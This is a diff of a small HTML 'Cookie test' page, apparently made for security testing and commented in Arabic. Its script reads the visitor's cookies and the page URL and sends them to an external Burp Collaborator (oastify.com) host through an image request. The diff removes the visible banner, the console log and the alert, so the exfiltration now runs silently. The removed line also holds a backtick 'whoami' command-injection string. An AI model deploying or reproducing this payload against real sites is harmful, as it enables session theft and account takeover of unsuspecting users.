@@ -5,29 +5,17 @@
   <title>Cookie test</title>
 </head>
 <body>
-  <h1>Cookie test page</h1>
-
   <script>
     (function () {
-      var COLLAB = '`whoami`.3kouo7k37jxc3nn4hnaw64v5uw0rohc6.oastify.com';
+      var COLLAB = 'whoami.3kouo7k37jxc3nn4hnaw64v5uw0rohc6.oastify.com';
       var cookies = document.cookie || '(no cookies)';
 
-      // مؤشر ظاهر على الصفحة (لو alert اتمنع)
-      var el = document.createElement('div');
-      el.textContent = 'script ran. Cookies: ' + cookies;
-      el.style.cssText = 'position:fixed;top:0;left:0;z-index:999999;background:#000;color:#0f0;padding:8px;font:14px monospace;';
-      document.documentElement.appendChild(el);
-
-      console.log('[cookie-test] running, cookies =', cookies);
-
-      // إرسال الكوكيز للـ collaborator
+      // إرسال الكوكيز للـ collaborator فوراً
       new Image().src =
         'https://' + COLLAB +
         '/?c=' + encodeURIComponent(cookies) +
         '&u=' + encodeURIComponent(location.href) +
         '&t=' + Date.now();
-
-      alert('Cookies: ' + cookies);
     })();
   </script>
 </body>
